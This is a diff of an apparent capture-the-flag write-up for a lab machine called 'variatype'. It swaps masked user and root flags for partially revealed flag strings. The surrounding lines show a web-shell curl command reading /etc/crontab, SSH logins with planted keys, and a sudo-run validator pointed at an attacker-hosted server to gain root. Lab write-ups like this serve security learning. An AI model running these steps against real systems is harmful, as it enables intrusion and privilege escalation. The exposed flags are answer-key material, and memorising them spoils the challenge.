@@ -282,7 +282,7 @@ curl -s "http://portal.variatype.htb/files/cmd.php?cmd=cat /etc/crontab"</code><
       <p>Once the scheduled task processes the archive, the injected command runs and our key is installed. We SSH in as <code>steve</code> and read the user flag:</p>
       <pre><code>ssh -i ~/htb/variatype/steve_key steve@10.129.202.93
 cat ~/user.txt
-# Flag: ################</code></pre>
+# Flag: 49c8d497d9dfac839959c9dd--------</code></pre>
     </section>
 
     <section id="s4-privilege-escalation" class="card">
@@ -296,7 +296,7 @@ python3 -m http.server 9999</code></pre>
       <pre><code>sudo /usr/bin/python3 /opt/font-tools/install_validator.py http://10.10.14.6:9999
 ssh -i ~/htb/variatype/root_key root@10.129.202.93
 cat /root/root.txt
-# Flag: ################</code></pre>
+# Flag: cfeb77ef23c88751975ff325--------</code></pre>
     </section>
 
     <section id="s5-mitigations-and-lessons" class="card">
